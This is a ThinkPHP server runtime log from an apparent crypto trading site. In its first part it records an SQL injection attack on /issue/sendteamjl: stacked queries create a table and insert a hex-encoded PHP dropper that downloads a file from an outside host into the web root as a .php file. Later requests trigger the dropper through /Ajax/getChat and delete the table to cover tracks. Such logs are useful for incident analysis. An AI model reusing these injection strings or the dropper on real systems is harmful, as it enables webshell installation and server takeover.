@@ -1,0 +1,505 @@
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /index.php/Home/Queue/version.html
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000032s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005647s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000955s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004339s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005660s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /index.php/Home/Queue/version.html
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000023s ]
+INFO: [ app_init ] --END-- [ RunTime:0.007802s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000995s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005582s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006937s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /issue/sendteamjl
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000024s ]
+INFO: [ app_init ] --END-- [ RunTime:0.016147s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000874s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004055s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005264s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0054s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0014s ]
+SQL: SHOW COLUMNS FROM `tw_user` [ RunTime:0.0062s ]
+SQL: SELECT `id`,`username` FROM `tw_user` WHERE `id` = 574 LIMIT 1   [ RunTime:0.0015s ]
+SQL: SHOW COLUMNS FROM `tw_user_coin` [ RunTime:0.0041s ]
+SQL: SELECT * FROM `tw_user_coin` WHERE `userid` = 574 LIMIT 1   [ RunTime:0.0026s ]
+SQL: UPDATE `tw_user_coin` SET `usdtd`=usdtd+0 and 17981296;create table tw_chat (id int, status int, content text);select WHERE `userid` = 574 [ RunTime:0.0067s ]
+NOTIC: [8] Undefined variable: type /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 243 行.
+NOTIC: [8] Undefined variable: str /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 246 行.
+SQL: SHOW COLUMNS FROM `tw_bill` [ RunTime:0.0024s ]
+ERR: 1048:Column 'username' cannot be null
+ [ SQL语句 ] : INSERT INTO `tw_bill` (`uid`,`username`,`num`,`coinname`,`afternum`,`type`,`addtime`,`st`,`remark`) VALUES ('574',NULL,'0 and 17981296;create table tw_chat (id int, status int, content text);select','usdt','0',NULL,'2024-07-26 03:46:47','1',NULL)
+
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /issue/sendteamjl
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000026s ]
+INFO: [ app_init ] --END-- [ RunTime:0.006077s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001027s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004549s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006032s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0021s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0008s ]
+SQL: SHOW COLUMNS FROM `tw_user` [ RunTime:0.0021s ]
+SQL: SELECT `id`,`username` FROM `tw_user` WHERE `id` = 574 LIMIT 1   [ RunTime:0.0005s ]
+SQL: SHOW COLUMNS FROM `tw_user_coin` [ RunTime:0.0032s ]
+SQL: SELECT * FROM `tw_user_coin` WHERE `userid` = 574 LIMIT 1   [ RunTime:0.0015s ]
+SQL: UPDATE `tw_user_coin` SET `usdtd`=usdtd+0 and 17981296;create table tw_chat (id int, status int, content text);select WHERE `userid` = 574 [ RunTime:0.0075s ]
+NOTIC: [8] Undefined variable: type /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 243 行.
+NOTIC: [8] Undefined variable: str /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 246 行.
+SQL: SHOW COLUMNS FROM `tw_bill` [ RunTime:0.0018s ]
+ERR: 1048:Column 'username' cannot be null
+ [ SQL语句 ] : INSERT INTO `tw_bill` (`uid`,`username`,`num`,`coinname`,`afternum`,`type`,`addtime`,`st`,`remark`) VALUES ('574',NULL,'0 and 17981296;create table tw_chat (id int, status int, content text);select','usdt','0',NULL,'2024-07-26 03:46:47','1',NULL)
+
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /issue/sendteamjl
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000030s ]
+INFO: [ app_init ] --END-- [ RunTime:0.006999s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001095s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004655s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006122s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0023s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0006s ]
+SQL: SHOW COLUMNS FROM `tw_user` [ RunTime:0.0018s ]
+SQL: SELECT `id`,`username` FROM `tw_user` WHERE `id` = 574 LIMIT 1   [ RunTime:0.0006s ]
+SQL: SHOW COLUMNS FROM `tw_user_coin` [ RunTime:0.0088s ]
+SQL: SELECT * FROM `tw_user_coin` WHERE `userid` = 574 LIMIT 1   [ RunTime:0.0032s ]
+SQL: UPDATE `tw_user_coin` SET `usdtd`=usdtd+0 and 17981296;insert  tw_chat values (3,1, 0x0d0a0d0a636f70792822687474703a2f2f30756e2e746f702f796a2f496b5568754d542e706e67222c245f5345525645525b27444f43554d454e545f524f4f54275d2e222f52756e74696d652f54656d702f37306164613164383165393364626262636263353437353434363066613434392e7068222e227022293b756e6c696e6b285f5f46494c455f5f293b23);select WHERE `userid` = 574 [ RunTime:0.0166s ]
+NOTIC: [8] Undefined variable: type /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 243 行.
+NOTIC: [8] Undefined variable: str /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 246 行.
+SQL: SHOW COLUMNS FROM `tw_bill` [ RunTime:0.0023s ]
+ERR: 1048:Column 'username' cannot be null
+ [ SQL语句 ] : INSERT INTO `tw_bill` (`uid`,`username`,`num`,`coinname`,`afternum`,`type`,`addtime`,`st`,`remark`) VALUES ('574',NULL,'0 and 17981296;insert  tw_chat values (3,1, 0x0d0a0d0a636f70792822687474703a2f2f30756e2e746f702f796a2f496b5568754d542e706e67222c245f5345525645525b27444f43554d454e545f524f4f54275d2e222f52756e74696d652f54656d702f37306164613164383165393364626262636263353437353434363066613434392e7068222e227022293b756e6c696e6b285f5f46494c455f5f293b23);select','usdt','0',NULL,'2024-07-26 03:46:47','1',NULL)
+
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /issue/sendteamjl
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000027s ]
+INFO: [ app_init ] --END-- [ RunTime:0.007125s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001050s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004565s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006021s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0017s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0006s ]
+SQL: SHOW COLUMNS FROM `tw_user` [ RunTime:0.0021s ]
+SQL: SELECT `id`,`username` FROM `tw_user` WHERE `id` = 574 LIMIT 1   [ RunTime:0.0006s ]
+SQL: SHOW COLUMNS FROM `tw_user_coin` [ RunTime:0.0031s ]
+SQL: SELECT * FROM `tw_user_coin` WHERE `userid` = 574 LIMIT 1   [ RunTime:0.0018s ]
+SQL: UPDATE `tw_user_coin` SET `usdtd`=usdtd+0 and 17981296;insert  tw_chat values (3,1, 0x0d0a0d0a636f70792822687474703a2f2f30756e2e746f702f796a2f496b5568754d542e706e67222c245f5345525645525b27444f43554d454e545f524f4f54275d2e222f52756e74696d652f54656d702f37306164613164383165393364626262636263353437353434363066613434392e7068222e227022293b756e6c696e6b285f5f46494c455f5f293b23);select WHERE `userid` = 574 [ RunTime:0.0305s ]
+NOTIC: [8] Undefined variable: type /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 243 行.
+NOTIC: [8] Undefined variable: str /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 246 行.
+SQL: SHOW COLUMNS FROM `tw_bill` [ RunTime:0.0257s ]
+ERR: 1048:Column 'username' cannot be null
+ [ SQL语句 ] : INSERT INTO `tw_bill` (`uid`,`username`,`num`,`coinname`,`afternum`,`type`,`addtime`,`st`,`remark`) VALUES ('574',NULL,'0 and 17981296;insert  tw_chat values (3,1, 0x0d0a0d0a636f70792822687474703a2f2f30756e2e746f702f796a2f496b5568754d542e706e67222c245f5345525645525b27444f43554d454e545f524f4f54275d2e222f52756e74696d652f54656d702f37306164613164383165393364626262636263353437353434363066613434392e7068222e227022293b756e6c696e6b285f5f46494c455f5f293b23);select','usdt','0',NULL,'2024-07-26 03:46:47','1',NULL)
+
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /Ajax/getChat
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000019s ]
+INFO: [ app_init ] --END-- [ RunTime:0.004205s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000746s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004662s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005751s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0018s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0007s ]
+SQL: SHOW COLUMNS FROM `tw_chat` [ RunTime:0.0012s ]
+SQL: SELECT * FROM `tw_chat` WHERE `status` = 1 ORDER BY id desc LIMIT 500   [ RunTime:0.0007s ]
+NOTIC: [8] Undefined index: username /www/wwwroot/z.ayym.cc/Application/Home/Controller/AjaxController.class.php 第 691 行.
+NOTIC: [8] Undefined index: username /www/wwwroot/z.ayym.cc/Application/Home/Controller/AjaxController.class.php 第 691 行.
+
+[ 2024-07-26T03:46:47+08:00 ] 103.224.81.97 /Ajax/getChat
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000021s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005742s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000870s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005729s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006958s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0020s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0006s ]
+SQL: SHOW COLUMNS FROM `tw_chat` [ RunTime:0.0011s ]
+SQL: SELECT * FROM `tw_chat` WHERE `status` = 1 ORDER BY id desc LIMIT 500   [ RunTime:0.0006s ]
+NOTIC: [8] Undefined index: username /www/wwwroot/z.ayym.cc/Application/Home/Controller/AjaxController.class.php 第 691 行.
+NOTIC: [8] Undefined index: username /www/wwwroot/z.ayym.cc/Application/Home/Controller/AjaxController.class.php 第 691 行.
+
+[ 2024-07-26T03:46:48+08:00 ] 103.224.81.97 /issue/sendteamjl
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000024s ]
+INFO: [ app_init ] --END-- [ RunTime:0.004690s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000884s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.005946s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.007230s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0034s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0008s ]
+SQL: SHOW COLUMNS FROM `tw_user` [ RunTime:0.0020s ]
+SQL: SELECT `id`,`username` FROM `tw_user` WHERE `id` = 574 LIMIT 1   [ RunTime:0.0013s ]
+SQL: SHOW COLUMNS FROM `tw_user_coin` [ RunTime:0.0047s ]
+SQL: SELECT * FROM `tw_user_coin` WHERE `userid` = 574 LIMIT 1   [ RunTime:0.0024s ]
+SQL: UPDATE `tw_user_coin` SET `usdtd`=usdtd+0 and 17981296;delete from tw_chat;select WHERE `userid` = 574 [ RunTime:0.0561s ]
+NOTIC: [8] Undefined variable: type /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 243 行.
+NOTIC: [8] Undefined variable: str /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 246 行.
+SQL: SHOW COLUMNS FROM `tw_bill` [ RunTime:0.0015s ]
+ERR: 1048:Column 'username' cannot be null
+ [ SQL语句 ] : INSERT INTO `tw_bill` (`uid`,`username`,`num`,`coinname`,`afternum`,`type`,`addtime`,`st`,`remark`) VALUES ('574',NULL,'0 and 17981296;delete from tw_chat;select','usdt','0',NULL,'2024-07-26 03:46:48','1',NULL)
+
+[ 2024-07-26T03:46:48+08:00 ] 103.224.81.97 /issue/sendteamjl
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000022s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005118s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000791s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004403s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005524s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0021s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0014s ]
+SQL: SHOW COLUMNS FROM `tw_user` [ RunTime:0.0015s ]
+SQL: SELECT `id`,`username` FROM `tw_user` WHERE `id` = 574 LIMIT 1   [ RunTime:0.0011s ]
+SQL: SHOW COLUMNS FROM `tw_user_coin` [ RunTime:0.0032s ]
+SQL: SELECT * FROM `tw_user_coin` WHERE `userid` = 574 LIMIT 1   [ RunTime:0.0021s ]
+SQL: UPDATE `tw_user_coin` SET `usdtd`=usdtd+0 and 17981296;delete from tw_chat;select WHERE `userid` = 574 [ RunTime:0.0982s ]
+NOTIC: [8] Undefined variable: type /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 243 行.
+NOTIC: [8] Undefined variable: str /www/wwwroot/z.ayym.cc/Application/Home/Controller/IssueController.class.php 第 246 行.
+SQL: SHOW COLUMNS FROM `tw_bill` [ RunTime:0.0016s ]
+ERR: 1048:Column 'username' cannot be null
+ [ SQL语句 ] : INSERT INTO `tw_bill` (`uid`,`username`,`num`,`coinname`,`afternum`,`type`,`addtime`,`st`,`remark`) VALUES ('574',NULL,'0 and 17981296;delete from tw_chat;select','usdt','0',NULL,'2024-07-26 03:46:48','1',NULL)
+
+[ 2024-07-26T04:56:16+08:00 ] 14.155.55.168 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000036s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005572s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001134s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004329s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005852s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0046s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0016s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T07:02:11+08:00 ] 14.155.100.231 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000030s ]
+INFO: [ app_init ] --END-- [ RunTime:0.006038s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.001089s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004641s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.006128s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0116s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0017s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T09:03:35+08:00 ] 14.155.100.231 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000030s ]
+INFO: [ app_init ] --END-- [ RunTime:0.010981s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000865s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004621s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005865s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0033s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0007s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T11:01:55+08:00 ] 14.155.100.231 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000030s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005327s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000885s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.003857s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005060s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0036s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0035s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T13:10:22+08:00 ] 14.155.100.231 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000031s ]
+INFO: [ app_init ] --END-- [ RunTime:0.004944s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000914s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004246s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005553s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0049s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0013s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T15:16:32+08:00 ] 14.155.100.231 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000028s ]
+INFO: [ app_init ] --END-- [ RunTime:0.011222s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000877s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.003925s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005137s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0054s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0009s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T17:07:01+08:00 ] 14.155.100.231 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000032s ]
+INFO: [ app_init ] --END-- [ RunTime:0.008309s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.000943s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004330s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.005617s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0031s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0009s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T19:02:46+08:00 ] 14.155.100.231 /Trade/tradelist
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000036s ]
+INFO: [ app_init ] --END-- [ RunTime:0.007107s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.002324s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.043171s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.046140s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0067s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0016s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+
+[ 2024-07-26T19:47:25+08:00 ] 157.254.20.4 /
+INFO: [ app_init ] --START--
+INFO: Run Behavior\BuildLiteBehavior [ RunTime:0.000037s ]
+INFO: [ app_init ] --END-- [ RunTime:0.005872s ]
+INFO: [ app_begin ] --START--
+INFO: Run Behavior\ReadHtmlCacheBehavior [ RunTime:0.008975s ]
+INFO: Run Behavior\CheckLangBehavior [ RunTime:0.004411s ]
+INFO: [ app_begin ] --END-- [ RunTime:0.013887s ]
+SQL: SHOW COLUMNS FROM `tw_config` [ RunTime:0.0197s ]
+SQL: SELECT `webname` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0006s ]
+SQL: SHOW COLUMNS FROM `tw_ctmarket` [ RunTime:0.0061s ]
+SQL: SELECT `coinname`,`id` FROM `tw_ctmarket` WHERE `status` = 1  [ RunTime:0.0014s ]
+SQL: SELECT `wapsildea`,`wapsildeb`,`wapsildec`,`wapsilded`,`waplogo` FROM `tw_config` WHERE `id` = 1 LIMIT 1   [ RunTime:0.0004s ]
+INFO: [ view_parse ] --START--
+INFO: [ template_filter ] --START--
+INFO: Run Behavior\ContentReplaceBehavior [ RunTime:0.000961s ]
+INFO: [ template_filter ] --END-- [ RunTime:0.001300s ]
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8] Undefined variable: uid /www/wwwroot/z.ayym.cc/Runtime/Cache/Home/2a94b8bda04ff446dcedd42276fc99ee.php 第 252 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
+NOTIC: [8192] preg_replace(): The /e modifier is deprecated, use preg_replace_callback instead /www/wwwroot/z.ayym.cc/ThinkPHP/Common/functions.php 第 157 行.
